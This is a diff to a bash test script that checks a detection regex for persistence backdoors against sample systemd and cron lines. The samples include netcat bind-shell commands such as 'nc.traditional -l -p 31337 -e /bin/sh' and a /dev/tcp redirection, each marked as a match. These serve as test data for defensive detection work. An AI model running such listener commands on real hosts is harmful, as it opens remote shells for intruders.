@@ -3,7 +3,7 @@
 REPO=$(cd "$(dirname "$0")/../.." && pwd)
 pass=0 fail=0
 eq() { if [[ $2 == "$3" ]]; then pass=$((pass+1)); else fail=$((fail+1)); echo "FAIL $1: want '$2' got '$3'"; fi; }
-eval "$(grep -E "^LISTEN_RE=" "$REPO/100-persistence.sh")"
+if grep -qE "^LISTEN_RE=" "$REPO/100-persistence.sh"; then eval "$(grep -E "^LISTEN_RE=" "$REPO/100-persistence.sh")"; else CP_STATE_DIR=$(mktemp -d); export CP_STATE_DIR; . "$REPO/lib/common.sh"; fi
 m() { grep -Eq "$LISTEN_RE" <<<"$1" && echo yes || echo no; }
 eq "nc -lvnp 4444" yes "$(m 'ExecStart=/bin/nc -lvnp 4444')"
 eq "nc.traditional -l -p 31337 -e /bin/sh" yes "$(m 'nc.traditional -l -p 31337 -e /bin/sh')"
@@ -32,4 +32,10 @@ eq "cron: nc -k -l" yes "$(c '@reboot root nc -k -l 7612')"
 eq "cron: wget -nc -l 2 (a mirror job) stays" no "$(c '15 3 * * * root wget -nc -r -l 2 http://files.example.invalid/')"
 eq "cron: nc -z and then ls -l stays" no "$(c '0 * * * * nc -z db 5432 && ls -l /srv')"
 eq "cron: a commented line stays" no "$(c '# * * * * * nc -l 4444')"
+eq "nc -z and then a program with -c" no "$(m 'ExecStart=/bin/sh -c "nc -z localhost 3306 && exec gunicorn -c conf app"')"
+eq "nc -z or ls -l" no "$(m 'nc -z db 5432 || ls -l /srv')"; eq "nc; tar -c" no "$(m 'nc -w 2 host 9 ; tar -c /srv')"
+eq "wait loop: echo >/dev/tcp ... 2>&1" no "$(m '(echo >/dev/tcp/db/5432) >/dev/null 2>&1')"
+eq "wait loop in bash -c" no "$(m "timeout 1 bash -c '</dev/tcp/db/5432' >/dev/null 2>&1")"
+eq "health check over fd 3" no "$(m 'exec 3<>/dev/tcp/localhost/8080; cat <&3')"
+eq "sh with 0>&1" yes "$(m 'cat </dev/tcp/203.0.113.5/80 0>&1')"
 echo "listen-re: $pass passed, $fail failed"; (( fail == 0 ))
